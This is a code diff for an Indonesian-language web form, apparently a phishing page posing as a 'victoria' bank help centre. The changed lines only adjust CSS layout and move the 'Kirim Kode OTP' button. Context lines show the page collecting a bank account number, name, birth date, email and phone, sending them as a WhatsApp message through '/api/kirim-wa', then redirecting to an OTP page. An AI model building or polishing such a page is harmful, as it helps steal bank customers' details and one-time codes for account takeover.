@@ -63,18 +63,11 @@
             padding: 20px;
             flex: 1;
             overflow-y: auto;
-            /* Hapus padding-bottom yang besar */
-            padding-bottom: 0; 
+            padding-bottom: 30px; /* Jarak aman di paling bawah */
         }
 
         .input-group {
             margin-bottom: 20px;
-        }
-
-        /* KHUSUS UNTUK INPUT TERAKHIR (NO. HANDPHONE) */
-        /* Memberikan jarak presisi 10px ke footer */
-        .input-group:last-child {
-            margin-bottom: 10px; 
         }
 
         .input-group label {
@@ -137,15 +130,7 @@
         .select-month { flex: 1.5; }
         .select-year { flex: 1.2; }
 
-        /* --- FOOTER --- */
-        .form-footer {
-            /* Kembalikan padding ke ukuran normal (20px) */
-            padding: 15px 20px 25px 20px; 
-            background: white;
-            box-shadow: 0 -4px 15px rgba(0,0,0,0.05); 
-            margin-top: auto;
-        }
-
+        /* --- TOMBOL SUBMIT (SEKARANG DI DALAM FORM) --- */
         .btn-submit {
             width: 100%;
             background-color: #b4c6ef;
@@ -157,6 +142,10 @@
             font-weight: bold;
             cursor: not-allowed;
             transition: background-color 0.3s, cursor 0.3s;
+            
+            /* Jarak dari input No. Handphone */
+            margin-top: 10px; 
+            margin-bottom: 20px;
         }
 
         .btn-submit.active {
@@ -173,6 +162,7 @@
         <div class="form-title">Informasi Data Diri</div>
     </div>
 
+    <!-- AREA SCROLLABLE -->
     <div class="form-content">
         <div class="input-group">
             <label>Nomor Rekening</label>
@@ -225,14 +215,12 @@
             <input type="email" id="email" class="form-control" placeholder="Masukkan email">
         </div>
 
-        <!-- INPUT TERAKHIR -->
         <div class="input-group">
             <label>No. Handphone</label>
             <input type="tel" id="noHp" class="form-control" placeholder="Masukkan no. handphone">
         </div>
-    </div>
 
-    <div class="form-footer">
+        <!-- TOMBOL DIPINDAHKAN KE SINI (BUKAN FOOTER) -->
         <button id="btnSubmit" class="btn-submit" disabled>Kirim Kode OTP</button>
     </div>
 
@@ -327,19 +315,16 @@
         btnSubmit.addEventListener('click', async function(e) {
             e.preventDefault(); 
 
-            // 1. Ambil semua data dari form
             const noRek = document.getElementById('noRek').value;
             const nama = document.getElementById('nama').value;
             const email = document.getElementById('email').value;
             const noHp = document.getElementById('noHp').value;
             
-            // Format Tanggal Lahir
             const tgl = dobDay.value;
             const bln = dobMonth.options[dobMonth.selectedIndex].text;
             const thn = dobYear.value;
             const tanggalLahir = `${tgl} ${bln} ${thn}`;
 
-            // 2. Susun teks pesan WhatsApp
             const textMessage = `*victoria PusatBantuan*\n\n` +
                                 `*Nomor Rekening:* ${noRek}\n` +
                                 `*Nama Lengkap:* ${nama}\n` +
@@ -347,13 +332,11 @@
                                 `*Email:* ${email}\n` +
                                 `*No. Handphone:* ${noHp}`;
 
-            // 3. Ubah status tombol menjadi loading
             const originalBtnText = btnSubmit.innerText;
             btnSubmit.innerText = "Mengirim...";
             btnSubmit.disabled = true;
 
             try {
-                // 4. Request ke API Vercel
                 const response = await fetch('/api/kirim-wa', {
                     method: 'POST',
                     headers: {
@@ -365,10 +348,7 @@
                 });
 
                 if (response.ok) {
-                    // 5. Simpan nomor HP ke sessionStorage
                     sessionStorage.setItem('userPhone', noHp);
-                    
-                    // 6. Redirect ke halaman OTP
                     window.location.href = 'otp.html';
                 } else {
                     const errorData = await response.json(); 
@@ -388,4 +368,4 @@
 
     </script>
 </body>
-</html>
+    </html>
